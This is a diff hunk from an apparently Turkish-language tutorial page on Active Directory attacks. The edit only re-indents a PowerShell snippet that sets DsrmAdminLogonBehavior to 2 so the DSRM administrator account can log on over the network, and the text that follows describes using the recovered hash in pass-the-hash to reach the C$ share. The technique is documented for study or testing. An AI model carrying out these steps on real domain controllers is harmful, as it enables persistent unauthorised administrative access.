@@ -16,9 +16,9 @@ $lsaPath = 'HKLM:\SYSTEM\CurrentControlSet\Control\Lsa'
 $current = Get-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -ErrorAction SilentlyContinue
 
 if ($null -eq $current) {
-New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
+    New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
 } else {
-Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
+    Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
 }
 ```
 Kurtarılan hash daha sonra yönetici `C$` paylaşımı gibi kaynaklara erişmek için bir pass-the-hash oturumunda kullanılabilir. Bu yerel hesap için `/domain` değeri olarak domain controller'ın bilgisayar adını kullanın:<sup>[[3]](#references)</sup>
